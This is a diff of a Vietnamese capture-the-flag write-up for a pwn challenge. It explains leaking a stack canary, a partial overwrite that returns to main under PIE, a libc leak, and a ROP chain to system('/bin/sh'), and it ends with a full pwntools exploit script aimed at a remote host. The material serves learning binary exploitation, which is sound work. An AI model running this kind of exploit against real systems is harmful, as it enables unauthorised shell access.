@@ -9,12 +9,13 @@
 # Lớp bảo vệ
 <img width="1060" height="217" alt="Screenshot 2026-12-20 234257" src="https://github.com/user-attachments/assets/71442bd4-1a1d-40d0-bb79-643a19e118a9" />
 
-- Do là PIE bật nên em định là khi leak canary sẽ leak luôn cả saved-rip của hàm gift() để lấy địa chỉ binary. Rồi ở lần read thứ 2 em sẽ return về hàm main() để chạy lại hàm gift() tiếp tục exploit
+- Do là PIE bật nên em định là khi leak canary sẽ leak luôn cả saved-rip của hàm gift() để lấy địa chỉ binary. Rồi ở lần read thứ 2 em sẽ return về hàm main() để chạy lại hàm gift() tiếp tục exploit.
+- Lần thứ 2 em sẽ leak địa chỉ libc sau đó lấy gadget cần thiết và nhảy vào hàm system()
+
 
 # Khai thác
 ### Leak Canary
 '''
-// LEAK CANARY
 payload = b'A'*25
 p.sendafter(b'> ',payload)
 p.recvuntil(b'A'*25)
@@ -27,4 +28,105 @@ main = saved_rbp + 0x28
 '''
 <img width="1477" height="416" alt="Screenshot 2026-12-21 011228" src="https://github.com/user-attachments/assets/58b3684f-0c80-4dc6-9f82-9edbf0c75d97" />
 
-- Sau khi leak canary thì em thấy là hàm puts() nó chỉ in ra được tới 6 byte của saved-rbp. Vì lúc này không có cách leak được saved-rip                                  
+- Sau khi leak canary thì em thấy là hàm puts() nó chỉ in ra được tới 6 byte của saved-rbp. Vì lúc này không có cách leak được saved-rip để lấy địa chỉ nên em đã chuyển hướng sang dùng địa chỉ saved-rbp, là địa chỉ Stack mà em leak được.
+- Vì có địa chỉ Stack nên em có thể tính offset đến các địa chỉ khác trên Stack, rồi em có thể ghi đè saved-rip bằng địa chỉ mình muốn. Nhưng không có địa chỉ nào mà em có thể khai thác được.
+- Lúc này em khá bí vì nên đã nhờ gợi ý từ các anh và được gợi ý là thử đi theo hướng ban đầu của em là return về hàm main, không cần đến Stack. Nhưng em vẫn mất rất lâu thời gian suy nghĩ vì em nghĩ phải leak được binary thì mới quay về main mà khai thác tiếp được.
+- Đến khi nhận được gợi ý quan sát đặc điểm của địa chỉ binary hàm main() thì em mới tìm được cách quay về main mà không cần leak địa chỉ.
+
+<img width="738" height="846" alt="Screenshot 2026-12-21 141809" src="https://github.com/user-attachments/assets/c674ce00-b159-4a24-95ef-7526da181006" />
+
+- Điểm đặc biệt là dù địa chỉ binary random nhưng sau bao nhiều lần chạy thì 12 bit thấp của địa chỉ sẽ không bao giờ đổi (trong với đầu hàm main() là 2a2).
+
+<img width="860" height="538" alt="Screenshot 2026-12-21 143045" src="https://github.com/user-attachments/assets/e4bbf680-1d8c-4b7c-92e2-1790a9b6d656" />
+
+- Và khi so sánh địa chỉ đầu hàm main() ở địa chỉ hàm main() ở saved-rip thì em thấy chỉ khác có 1 byte đầu. Nên em chỉ cần ghi đè saved-rip 1 byte là `a2` thì sẽ nhảy luôn về được đầu hàm main.
+
+### RETURN TO MAIN
+```
+payload = b'A'*24
+payload += p64(canary)
+payload += p64(0)
+payload += p8(0xa2)
+p.sendafter(b'> ',payload)
+```
+- Sau khi nhảy về main thì em sẽ leak tiếp libc
+
+### LIBC LEAK
+```
+payload = b'P'*0x40
+p.sendafter(b'> ',payload)
+p.recvuntil(b'P'*0x40)
+libc_leak = u64(p.recv(6) + b'\0\0')
+print(hex(libc_leak))
+libc.address = libc_leak-0x2a641
+```
+<img width="507" height="55" alt="Screenshot 2026-12-21 144448" src="https://github.com/user-attachments/assets/70eb4738-0846-4561-951f-53aade33a088" />
+- Leak được libc thì em sẽ tính offset để có được libc base rồi tìm gadget
+
+### RETURN TO SYSTEM
+```
+pop_rdi = 0x000000000003d61d + libc.address
+payload = b'A'*24 + p64(canary) + p64(0) + p64(pop_rdi) + p64(next(libc.search(b'/bin/sh'))) + p64(libc.sym['system'])
+p.sendafter(b'> ', payload)
+```
+<img width="937" height="270" alt="Screenshot 2026-12-21 145448" src="https://github.com/user-attachments/assets/f92b1e71-cd65-4235-91a7-4290bb966864" />
+
+# Script của em
+```
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./a_gift_for_AT23_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-2.44.so",checksec=False)
+
+context.binary = exe
+
+
+
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+            b*gift+89
+            c
+            ''')
+else:
+    p = remote("62.171.183.36", 30011)
+### LEAK CANARY
+payload = b'A'*25
+p.sendafter(b'> ',payload)
+p.recvuntil(b'A'*25)
+
+canary = u64(b'\x00' + p.recv(7))
+# saved_rbp = u64(p.recv(6)+b'\x00\x00')
+log.info("CANARY: " + hex(canary))
+# log.info("LEAK SAVED RBP: " + hex(saved_rbp))
+# main = saved_rbp + 0x28
+
+### RET TO MAIN
+payload = b'A'*24
+payload += p64(canary)
+payload += p64(0)
+payload += p8(0xa2)
+p.sendafter(b'> ',payload)
+
+### LIBC LEAK
+payload = b'P'*0x40
+p.sendafter(b'> ',payload)
+p.recvuntil(b'P'*0x40)
+libc_leak = u64(p.recv(6) + b'\0\0')
+print(hex(libc_leak))
+libc.address = libc_leak-0x2a641
+
+### RET TO SYSTEM
+pop_rdi = 0x000000000003d61d + libc.address
+payload = b'A'*24 + p64(canary) + p64(0) + p64(pop_rdi) + p64(next(libc.search(b'/bin/sh'))) + p64(libc.sym['system'])
+p.sendafter(b'> ', payload)
+p.interactive()
+```
+
+
+
+
